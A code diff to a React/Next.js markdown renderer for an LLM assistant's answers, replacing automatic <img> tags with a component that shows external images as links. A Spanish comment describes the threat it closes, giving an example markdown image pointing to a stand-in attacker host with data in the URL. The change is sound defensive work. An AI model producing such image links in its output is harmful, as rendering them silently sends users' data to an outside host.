@@ -4,6 +4,7 @@ import { createContext, useContext, useEffect, useMemo, type ComponentProps } fr
 import Link from 'next/link';
 import dynamic from 'next/dynamic';
 import { useT } from '@/lib/i18n/client';
+import { MarkdownImage } from '@/components/research/MarkdownImage';
 
 // react-markdown (con micromark/mdast, ~110 kB sin comprimir) solo hace falta
 // cuando el Cerebro pinta una respuesta. Importado estático viajaba en el
@@ -88,9 +89,10 @@ const MARKDOWN_COMPONENTS: ComponentProps<typeof ReactMarkdownGfm>['components']
     pre: ({ node, ...props }) => (
         <pre className="my-2 max-w-full overflow-x-auto rounded-lg bg-slate-950/70 p-3 text-xs leading-5 first:mt-0 last:mb-0 [&_code]:bg-transparent [&_code]:p-0" {...props} />
     ),
-    img: ({ node, alt, ...props }) => (
-        // eslint-disable-next-line @next/next/no-img-element -- imagen del markdown del modelo, origen arbitrario: next/image exige dominios declarados
-        <img alt={alt ?? ''} className="my-2 max-w-full rounded-lg" loading="lazy" {...props} />
+    // Imagen externa = enlace, nunca <img> automático: un markdown del LLM
+    // con ![x](https://atacante/?datos) exfiltraría al pintar (MarkdownImage).
+    img: ({ node, src, alt, title }) => (
+        <MarkdownImage src={typeof src === 'string' ? src : undefined} alt={alt} title={title} />
     ),
     // w-max min-w-full: la tabla mide su ANCHO INTRINSECO (con w-full se
     // comprimía a la burbuja y en 390 px una tabla de 8 columnas partía
